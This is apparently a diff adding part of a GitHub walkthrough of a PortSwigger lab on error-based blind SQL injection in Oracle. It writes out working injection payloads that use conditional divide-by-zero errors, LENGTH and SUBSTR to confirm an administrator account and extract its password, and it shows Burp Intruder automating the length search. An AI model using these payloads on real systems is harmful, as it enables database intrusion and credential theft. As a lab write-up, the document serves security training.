@@ -154,3 +154,255 @@ now we need determine type of database.  add our query this will as following:
 
 
 
+
+
+
+this indicate that database type is Oracle because adding From Dual 
+
+because in oracle when select value it should identify specific column and the column can select this value from it .
+
+
+
+
+
+****
+
+
+
+
+
+ Now that you've crafted what appears to be a valid query, try submitting an invalid query while still preserving valid SQL syntax. For example, try querying a non-existent table name: 
+
+
+
+
+![6](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/26556461-ae20-41e6-9c19-07f48b6aa006)
+
+
+
+
+
+
+ This time, an error is returned. This behavior strongly suggests that your injection is being processed as a SQL query by the back-end. 
+
+
+
+
+****
+
+
+
+
+
+now add query as following :
+
+
+'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+
+
+
+
+
+![7](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/571f2282-49a6-4991-9237-11d2c8af8840)
+
+
+
+
+
+
+'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+- explain: breaking query with single quote ' and use operator with || for parsing query. then used first condition to check if this query true or false 
+if query true it will execute second condition and ignore the rest of query.
+if first condition is false it will ignore the second conation and will execute the rest of condition.
+
+- in our situation first condition (1=2) is false . the second condition (TO_CHAR(1/0)) will be ignored. and the last condition will be execute (ELSE '' END FROM users WHERE username='administrator')||')
+
+
+
+this mean it will check if administrator username is exist inside users table if exist will be ok if not  ill be 500 internal server error 
+
+
+
+
+
+
+
+
+****
+
+
+
+now we need to detect length of password of administrator user. in database there is function called LENGTH this can count how many characters are in the password of the administrator user.
+
+
+
+we will be editing in previous query to adding length function replace of (1=2)
+
+
+
+
+previous query       >>> '||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+
+new changing query   >>> '||(SELECT CASE WHEN LENGTH(password)>1 THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+
+
+
+
+
+
+add query and see what hppen :
+
+
+
+
+![8](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/a4f86dd9-74ec-4213-88c4-9e56428daa6b)
+
+
+
+
+
+
+
+now we get error because condition is indicated that password is larger than 1 and number 1 is smaller than main number of length . we atill add numer until we get OK in response, and this illustrate length of password 
+
+
+
+change number that coming after (>)
+
+
+Query: '||(SELECT CASE WHEN LENGTH(password)>2 THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+![9](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/7bcafb2a-e522-4572-a469-6471415f5d08)
+
+
+
+still 500 internal server error. this mean password is larger than 2 characters . still add until get OK in response 
+
+
+
+I get 500 internal server error until 19 character length add as following:
+
+
+
+![10](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/a8b41c98-a2c8-423a-a6a1-b878d47b584d)
+
+
+
+
+- if add character length 20 it will get ok this mean length of password is 19 character 
+
+
+
+![11](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/49b790f4-b266-4001-b740-443e6e90d05d)
+
+
+
+
+
+
+
+****
+
+
+
+
+
+
+- Note: another method of detecting length of password is using intruder. send request to intruder, then select number that after (>)
+
+
+
+
+![12](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/6fca051d-136a-4015-a642-899b411f66f7)
+
+
+
+
+
+goto payload. then payload settings. then add 25 
+
+
+
+
+
+
+
+![13](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/372965e2-3c3e-4306-b3ba-90c08dbe931e)
+
+
+
+
+
+
+
+start attack 
+
+
+
+
+![15](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/49cfc0c3-2705-4054-960c-42f84462e041)
+
+
+
+
+
+
+
+-all of status code with 500 Internal Server Error has length of password. after that 200 ok this mean length of password is larger than 19 characters
+
+
+
+
+
+
+****
+
+
+
+
+
+
+now we need to detect every single character of password we will use substr . The Oracle SUBSTR() function extracts a substring from a string of password.
+as we did in previous query, we will change the first condition as following:
+
+
+
+
+-previous query       >>> '||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+
+-new changing query   >>> '||(SELECT CASE WHEN SUBSTR(password,1,1)='a' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+
+ 
+- Explain:  '||(SELECT CASE WHEN SUBSTR(password,1,1)='a' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+
+
+
+
+
+
+
+
+
+
+
+![last](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/cb524895-1871-4b61-a6e7-e5a83777fda9)
+
+
+
+
+
+now we solve the lab 🥇 
